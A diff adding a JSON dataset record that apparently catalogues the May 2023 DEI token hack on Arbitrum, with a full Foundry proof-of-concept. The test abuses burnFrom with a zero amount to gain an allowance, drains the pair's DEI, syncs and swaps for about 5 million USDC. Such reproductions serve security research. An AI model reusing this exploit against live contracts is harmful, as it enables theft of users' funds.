@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230505_dei",
+  "slug": "dei_wrongimplementi",
+  "vuln_type": "wrong implemention",
+  "protocol_name": "DEI",
+  "attack_date": "2023-05-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "DEI - wrong implemention - Lost: ~5.4M USDC - Lost: ~5.4M USDC",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/eugenioclrc/status/1654576296507088906\n// @TX\n// https://arbiscan.io/tx/0xb1141785b7b94eb37c39c37f0272744c6e79ca1517529fec3f4af59d4c3c37ef\n\ninterface IStablePair {\n    function sync() external;\n    function skim() external;\n    function swap(uint256 amount0Out, uint256 amount1Out, address to, bytes calldata data) external;\n}\n\ninterface IDEI is IERC20 {\n    function burnFrom(address account, uint256 amount) external;\n}\n\ncontract DEIPocTest is Test {\n    IStablePair pair = IStablePair(0x7DC406b9B904a52D10E19E848521BbA2dE74888b);\n    IDEI DEI = IDEI(0xDE1E704dae0B4051e80DAbB26ab6ad6c12262DA0);\n    IERC20 USDC = IERC20(0xFF970A61A04b1cA14834A43f5dE4533eBDDB5CC8);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"arbitrum\", 87_626_024);\n    }\n\n    function testExploit() public {\n        console.log(\"DEI balance: \", DEI.balanceOf(address(this)));\n\n        DEI.approve(address(pair), type(uint256).max);\n        DEI.burnFrom(address(pair), 0);\n        DEI.transferFrom(address(pair), address(this), DEI.balanceOf(address(pair)) - 1);\n        console.log(\"DEI balance from attacker: \", DEI.balanceOf(address(this)));\n\n        pair.sync();\n\n        DEI.transfer(address(pair), DEI.balanceOf(address(this)));\n        pair.swap(0, 5_047_470_472_572, address(this), \"\");\n        console.log(\"USDC balance after: \", USDC.balanceOf(address(this)));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-05/DEI_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~5.4M USDC"
+  }
+}
